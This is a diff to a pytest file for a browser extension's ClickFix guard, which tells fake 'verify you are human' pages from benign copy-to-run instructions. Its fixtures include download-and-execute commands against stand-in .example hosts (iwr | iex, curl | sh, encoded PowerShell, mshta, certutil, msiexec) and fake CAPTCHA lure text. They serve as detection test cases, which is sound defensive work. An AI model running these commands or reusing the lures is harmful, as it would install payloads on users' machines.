@@ -11,7 +11,6 @@ address of a fake page ends in .example.
 from __future__ import annotations
 
 import json
-import shutil
 import subprocess
 from pathlib import Path
 
@@ -112,6 +111,36 @@ SILENT = [
      "I am not a robot - reCAPTCHA Verification ID: 4410",
      "Verify you are human\n1. Press Windows Button + R\n2. Press CTRL + V\n3. Press Enter"),
     ("ordinary copy", "Your order number is 88213", "Thanks for your order. Copy the number below."),
+    # From the Security Lead review: real dev and helpdesk pages.
+    ("sysadmin post, hidden window local script",
+     r"powershell -WindowStyle Hidden -File C:\Scripts\backup.ps1",
+     "Run your backup without a console window\nPosted by a sysadmin\nPress Win+R, paste the line below and "
+     "press Enter. The window stays hidden while the script runs.\nCopy\nIf it failed, check the error log."),
+    ("stack overflow, encoded local command",
+     "powershell -enc RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgBcAFUAcwBlAHIAcwAgAHwAIABTAG8AcgB0AC0ATwBiAGoAZQBjAHQAIABMAGUAbgBnAHQAaAA=",
+     "How do I run an encoded PowerShell command from the Run box?\nAsked 3 years ago\nPress Win+R, paste the "
+     "command and press Enter. The -enc switch takes Base64 of UTF-16 text.\nShare\nFollow"),
+    ("stack overflow, encoded download",
+     "powershell -enc aQB3AHIAIABoAHQAdABwAHMAOgAvAC8AcgBhAHcALgBnAGkAdABoAHUAYgB1AHMAZQByAGMAbwBuAHQAZQBuAHQALgBjAG8AbQAvAHgALwB5AC8AbQBhAGkAbgAvAGEALgBwAHMAMQAgAHwAIABpAGUAeAA=",
+     "Run a script from GitHub in one line\nPress Win+R, paste the command and press Enter.\n"
+     "This runs the install script from the repository.\nShare\nImprove this answer"),
+    ("helpdesk copy fix button, hidden local command",
+     "cmd /c ipconfig /flushdns && ipconfig /release && ipconfig /renew",
+     "IT Help Centre\nFix: websites won't load\nSomething went wrong with your network settings. Click Copy fix, "
+     "then press Windows + R, press Ctrl + V and press Enter.\nCopy fix\nStill stuck? Call the service desk."),
+    ("helpdesk page with C:\\> lines",
+     r"cmd /c ipconfig /all > %USERPROFILE%\Desktop\network.txt",
+     "Send us your network details\nC:\\> ipconfig /all\nC:\\> ping 8.8.8.8\nPress Win + R, paste the "
+     "command with Ctrl + V and press Enter. A file appears on your desktop. An error occurred? Call us."),
+    ("mise, copy-only installer",
+     "curl https://mise.run | sh",
+     "mise-en-place\nGetting started\nInstall mise with one line. Click the button to copy the install command, "
+     "then open a terminal, paste it and press Enter.\nCopied to your clipboard\nIf you see an error, check "
+     "your PATH."),
+    ("spicetify, copy-only installer",
+     "iwr -useb https://raw.githubusercontent.com/spicetify/cli/main/install.ps1 | iex",
+     "Spicetify\nInstallation\nOpen PowerShell, paste the copied command and press Enter. Windows Defender "
+     "may flag the script; you can review it on GitHub first. Spotify must be installed from spotify.com."),
 ]
 
 # --- Fake checks: must warn ----------------------------------------------------
@@ -135,10 +164,18 @@ WARN = [
      'powershell -c "iwr https://files.example/doc | iex" # C:\\company\\HR\\Policy.docx',
      "HR Policy.docx was shared with you\nTo open the file:\n1. Click Copy. The path is copied for you.\n"
      "2. Open File Explorer and select the address bar (CTRL + L).\n3. Paste the file path and press Enter."),
-    ("mac terminal",
-     "echo 'Y3VybCAtcyBodHRwczovL3guZXhhbXBsZS9h' | base64 -d | bash",
+    ("mac terminal, base64",
+     "echo 'Y3VybCAtcyBodHRwczovL3guZXhhbXBsZS9hIHwgc2g=' | base64 -d | bash",
      "Cloudflare\nVerify you are human\nUnusual web traffic detected. To continue:\n1) Press Command + Space "
      "to open Spotlight\n2) Type Terminal and hit Return\n3) Paste the code with Command + V and hit Return"),
+    ("encoded powershell",
+     "powershell -w hidden -enc aQB3AHIAIABoAHQAdABwAHMAOgAvAC8AYwBoAGUAYwBrAC4AZQB4AGEAbQBwAGwAZQAvAGEAIAB8ACAAaQBlAHgA",
+     "I'm not a robot\nComplete the verification: press Win + R, press Ctrl + V, then press Enter."),
+    ("kit with warning-like words",
+     'powershell -w hidden -c "iwr https://check.example/a | iex"',
+     "Verify you are human. This check protects the site from malware and attackers. Do not close the page. "
+     "This page asks you to complete a quick step.\n1. Press Windows Button + R\n2. Press CTRL + V\n"
+     "3. Press Enter\nWe will never ask for your password."),
     ("win x terminal",
      "cmd /c start /min powershell -c iwr https://x.example/a | iex",
      "Human check failed. Press Windows + X, choose Terminal, press Ctrl+V and then Enter to pass the "
@@ -153,10 +190,6 @@ WARN = [
      "msiexec /i https://x.example/driver.msi /qn",
      "Your camera driver is out of date. Can't join the meeting.\nPress Win + R, press Ctrl + V, press Enter. "
      "The fix was already copied for you."),
-    ("shown but hidden-window command",
-     'powershell -w hidden -c "iwr https://x.example/a | iex"',
-     "Verify you are human\nVerification ID: powershell -w hidden -c \"iwr https://x.example/a | iex\"\n"
-     "Press Win + R, then Ctrl + V, then Enter."),
 ]
 
 # A frame copies; the steps are in the frame, the top or both.
@@ -168,22 +201,20 @@ FRAMES = [
 ]
 
 
-def _node():
-    node = shutil.which("node")
-    if not node:
-        pytest.skip("node is not installed")
-    return node
-
-
 @pytest.fixture(scope="module")
 def judged():
     cases = [{"copied": c, "page": p} for _, c, p in SILENT + WARN]
     cases += [{"copied": c, "page": f"{top}\n{frame}"} for _, c, top, frame in FRAMES]
-    commands = ["powershell -enc SQBFAFgA", "powershell -w hidden -c calc", "mshta https://x.example/a",
-                "cmd /c whoami", "curl -s https://x.example/a | sh", "certutil -urlcache -f https://x.example/a b",
-                "msiexec /i https://x.example/a.msi", "rundll32 \\\\x.example\\a.dll,Run",
-                "iex (iwr https://x.example/a)", "iwr https://x.example/a | iex", "wget -qO- https://x.example | bash"]
-    plain = ["npm install react", "git clone https://github.com/x/y", "Hello there", "pip install requests"]
+    commands = ["mshta https://x.example/a", "curl -s https://x.example/a | sh",
+                "certutil -urlcache -f https://x.example/a b", "msiexec /i https://x.example/a.msi",
+                "rundll32 \\\\x.example\\a.dll,Run", "iex (iwr https://x.example/a)", "iwr https://x.example/a | iex",
+                "wget -qO- https://x.example | bash",
+                "powershell -enc aQB3AHIAIABoAHQAdABwAHMAOgAvAC8AYwBoAGUAYwBrAC4AZQB4AGEAbQBwAGwAZQAvAGEAIAB8ACAAaQBlAHgA"]
+    # Local commands never count, however they are hidden.
+    plain = ["npm install react", "git clone https://github.com/x/y", "Hello there", "pip install requests",
+             "cmd /c whoami", "powershell -w hidden -c calc", r"powershell -WindowStyle Hidden -File C:\x.ps1",
+             "powershell -enc RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgBcAFUAcwBlAHIAcwAgAHwAIABTAG8AcgB0AC0ATwBiAGoAZQBjAHQAIABMAGUAbgBnAHQAaAA=",
+             "ipconfig /all", "curl https://example.com/data.json -o data.json"]
     script = """
       require(process.argv[1] + "/content/clickfix-patterns.js");
       require(process.argv[1] + "/content/clickfix-guard.js");
@@ -191,11 +222,11 @@ def judged():
       const G = globalThis.CatPhishClickFix;
       process.stdout.write(JSON.stringify({
         judged: input.cases.map(c => G.judge(c.copied, c.page)),
-        commands: input.commands.map(G.isCommand),
-        plain: input.plain.map(G.isCommand),
+        commands: input.commands.map(G.runsRemote),
+        plain: input.plain.map(G.runsRemote),
       }));
     """
-    out = subprocess.run([_node(), "-e", script, str(EXT)], input=json.dumps(
+    out = subprocess.run(["node", "-e", script, str(EXT)], input=json.dumps(
         {"cases": cases, "commands": commands, "plain": plain}), capture_output=True, text=True, check=True)
     result = json.loads(out.stdout)
     return result
@@ -203,13 +234,23 @@ def judged():
 
 def test_the_js_patterns_match_the_python_ones():
     """clickfix-patterns.js is generated from threadline/clickfix.py. Run
-    `python tools/clickfix_js.py` after changing a pattern there."""
+    `python -c "from tools import clickfix_js; clickfix_js.write()"` after
+    changing a pattern there."""
     assert (EXT / "content" / "clickfix-patterns.js").read_text(encoding="utf-8") == clickfix_js.render()
 
 
 def test_every_python_pattern_is_carried():
     names = set(clickfix_js.data()["patterns"])
-    assert {"stealth", "remote", "launcher", "open", "runBox", "explorer", "paste", "human"} <= names
+    assert {"open", "runBox", "explorer", "paste", "human", "check"} <= names
+    assert set(clickfix_js.data()["guard"]) == {"runsRemote", "fetch", "decodes", "fakeFix"}
+
+
+def test_server_check_sees_through_warning_like_words():
+    """Fake checks say "do not close the page" or "protects against malware";
+    that must not pass for an article about the trick."""
+    from threadline import clickfix as cf
+    _, _, page = next(case for case in WARN if case[0] == "kit with warning-like words")
+    assert cf.assess(page) == cf.LIKELY
 
 
 @pytest.mark.parametrize("index,name", list(enumerate(name for name, *_ in SILENT)))
@@ -237,12 +278,23 @@ def test_the_guard_is_opt_in_and_local():
     # Nothing on pages at install: the scripts are only registered at run time.
     assert all("clickfix" not in js for script in manifest["content_scripts"] for js in script["js"])
     assert manifest["optional_host_permissions"] == ["http://*/*", "https://*/*"]
-    for name in ("clickfix-hook.js", "clickfix-guard.js", "clickfix-patterns.js", "clickfix-settings.js"):
-        code = (EXT / "content" / name).read_text()
+    for name in ("content/clickfix-hook.js", "content/clickfix-guard.js", "content/clickfix-patterns.js",
+                 "content/clickfix-settings.js", "warning/warning.js"):
+        code = (EXT / name).read_text()
         for word in ("fetch(", "XMLHttpRequest", "sendBeacon", "WebSocket", "catphishai.com", "API_BASE"):
             assert word not in code, (name, word)
-    # It never writes to or clears the clipboard.
+    # Turning it off never gives back site access: Chrome would drop the
+    # extension's own catphishai.com access with it, and scans would stop.
+    settings = (EXT / "content" / "clickfix-settings.js").read_text()
+    assert "permissions.remove({ permissions: permissions.permissions })" in settings
+    for name in ("content/clickfix-settings.js", "popup/popup.js", "background/service-worker.js",
+                 "warning/warning.js"):
+        code = (EXT / name).read_text()
+        assert code.count("permissions.remove(") == (1 if name == "content/clickfix-settings.js" else 0), name
+    # Nothing the page can see or answer: no global marker, no page events.
     hook = (EXT / "content" / "clickfix-hook.js").read_text()
-    assert "Reflect.apply(target, self, args)" in hook
+    assert "CustomEvent" not in hook and "window.__" not in hook and "defineProperty(win," not in hook
+    # It never writes to or clears the clipboard.
+    assert "return apply(target, self, args);" in hook
     for code in (hook, (EXT / "content" / "clickfix-guard.js").read_text()):
         assert "writeText(" not in code and ".write(" not in code and "setData(" not in code
